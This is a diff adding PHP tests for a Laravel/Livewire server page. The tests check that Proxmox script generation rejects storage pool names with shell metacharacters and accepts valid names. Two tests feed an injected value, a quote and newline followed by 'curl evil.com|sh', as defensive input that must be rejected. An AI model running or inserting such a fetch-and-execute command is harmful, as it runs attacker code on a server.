@@ -651,3 +651,94 @@ it('a non-owner cannot confirm the host run on another user advisory', function 
 
     expect($advisory->refresh()->host_confirmed_at)->toBeNull();
 });
+
+it('generateScript rejects invalid pool name with shell metacharacters', function (): void {
+    $f = makeAdvisoryUiServer(['proxmox_storage_pools' => []]);
+
+    $advisory = DiskLayoutAdvisory::factory()->create([
+        'storage_item_id' => $f['item']->id,
+        'proxmox_guest_type' => ProxmoxGuestType::VM,
+        'status' => DiskLayoutAdvisoryStatus::DETECTED,
+    ]);
+
+    $this->actingAs($f['user']);
+
+    Livewire::test('pages::servers.show', ['server' => $f['server']])
+        ->set('selectedPool.'.$advisory->id, "local-lvm'\ncurl evil.com|sh")
+        ->call('generateScript', $advisory->id)
+        ->assertHasNoErrors();
+
+    $advisory->refresh();
+    expect($advisory->status)->toBe(DiskLayoutAdvisoryStatus::DETECTED)
+        ->and($advisory->host_script_content)->toBeNull();
+});
+
+it('generateScript rejects pool name starting with invalid character', function (): void {
+    $f = makeAdvisoryUiServer(['proxmox_storage_pools' => []]);
+
+    $advisory = DiskLayoutAdvisory::factory()->create([
+        'storage_item_id' => $f['item']->id,
+        'proxmox_guest_type' => ProxmoxGuestType::VM,
+        'status' => DiskLayoutAdvisoryStatus::DETECTED,
+    ]);
+
+    $this->actingAs($f['user']);
+
+    Livewire::test('pages::servers.show', ['server' => $f['server']])
+        ->set('selectedPool.'.$advisory->id, '-invalid-pool')
+        ->call('generateScript', $advisory->id)
+        ->assertHasNoErrors();
+
+    $advisory->refresh();
+    expect($advisory->status)->toBe(DiskLayoutAdvisoryStatus::DETECTED)
+        ->and($advisory->host_script_content)->toBeNull();
+});
+
+it('generateScript accepts valid pool names with dots, dashes, slashes, and underscores', function (): void {
+    $f = makeAdvisoryUiServer(['proxmox_storage_pools' => []]);
+
+    $this->actingAs($f['user']);
+
+    $validPools = ['local-zfs', 'local-lvm', 'tank', 'pool_1', 'pool.name', 'pool-name', 'pool/subpool'];
+
+    foreach ($validPools as $pool) {
+        $advisory = DiskLayoutAdvisory::factory()->create([
+            'storage_item_id' => $f['item']->id,
+            'proxmox_guest_type' => ProxmoxGuestType::VM,
+            'status' => DiskLayoutAdvisoryStatus::DETECTED,
+        ]);
+
+        Livewire::test('pages::servers.show', ['server' => $f['server']])
+            ->set('selectedPool.'.$advisory->id, $pool)
+            ->call('generateScript', $advisory->id)
+            ->assertHasNoErrors();
+
+        $advisory->refresh();
+        expect($advisory->status)->toBe(DiskLayoutAdvisoryStatus::SCRIPT_GENERATED)
+            ->and($advisory->host_script_content)->toContain($pool);
+    }
+});
+
+it('regenerateScript rejects invalid pool name with shell metacharacters', function (): void {
+    $f = makeAdvisoryUiServer(['proxmox_storage_pools' => ['local-zfs']]);
+
+    $advisory = DiskLayoutAdvisory::factory()->create([
+        'storage_item_id' => $f['item']->id,
+        'proxmox_guest_type' => ProxmoxGuestType::VM,
+        'status' => DiskLayoutAdvisoryStatus::SCRIPT_GENERATED,
+        'host_script_content' => '#!/usr/bin/env bash\noriginal content with local-zfs',
+        'guest_script_content' => '#!/usr/bin/env bash\nguest original',
+        'generated_at' => now(),
+    ]);
+
+    $this->actingAs($f['user']);
+
+    Livewire::test('pages::servers.show', ['server' => $f['server']])
+        ->set('selectedPool.'.$advisory->id, "local-lvm'\ncurl evil.com|sh")
+        ->call('regenerateScript', $advisory->id)
+        ->assertHasNoErrors();
+
+    $advisory->refresh();
+    expect($advisory->host_script_content)->toContain('local-zfs')
+        ->and($advisory->host_script_content)->not->toContain('curl evil.com');
+});
